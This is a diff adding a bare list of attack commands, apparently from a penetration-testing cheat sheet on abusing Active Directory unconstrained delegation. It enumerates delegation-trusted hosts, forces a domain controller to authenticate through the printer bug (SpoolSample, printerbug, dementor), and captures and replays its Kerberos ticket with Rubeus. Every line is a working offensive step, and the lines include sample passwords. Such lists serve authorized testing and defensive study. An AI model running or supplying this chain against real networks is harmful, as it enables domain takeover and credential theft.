@@ -1,0 +1,14 @@
+PS> Get-ADComputer -Filter {TrustedForDelegation -eq $True}
+bloodyAD -u user -p 'totoTOTOtoto1234*' -d crash.lab --host 10.100.10.5 get search --filter '(&(objectCategory=Computer)(userAccountControl:1.2.840.113556.1.4.803:=524288))' --attr sAMAccountName,userAccountControl
+$> ldapdomaindump -u "DOMAIN\\Account" -p "Password123*" 10.10.10.10
+grep TRUSTED_FOR_DELEGATION domain_computers.grep
+nxc ldap 10.10.10.10 -u username -p password --trusted-for-delegation
+ls \\dc01\pipe\spoolss
+python rpcdump.py DOMAIN/user:password@10.10.10.10
+Rubeus.exe monitor /interval:1
+.\SpoolSample.exe VICTIM-DC-NAME UNCONSTRAINED-SERVER-DC-NAME
+.\SpoolSample.exe DC01.HACKER.LAB HELPDESK.HACKER.LAB
+printerbug.py 'domain/username:password'@<VICTIM-DC-NAME> <UNCONSTRAINED-SERVER-DC-NAME>
+python dementor.py -d domain -u username -p password <UNCONSTRAINED-SERVER-DC-NAME> <VICTIM-DC-NAME>
+.\Rubeus.exe asktgs /ticket:<ticket base64> /service:LDAP/dc.lab.local,cifs/dc.lab.local /ptt
+.\Rubeus.exe asktgs /ticket:<ticket base64> /ptt
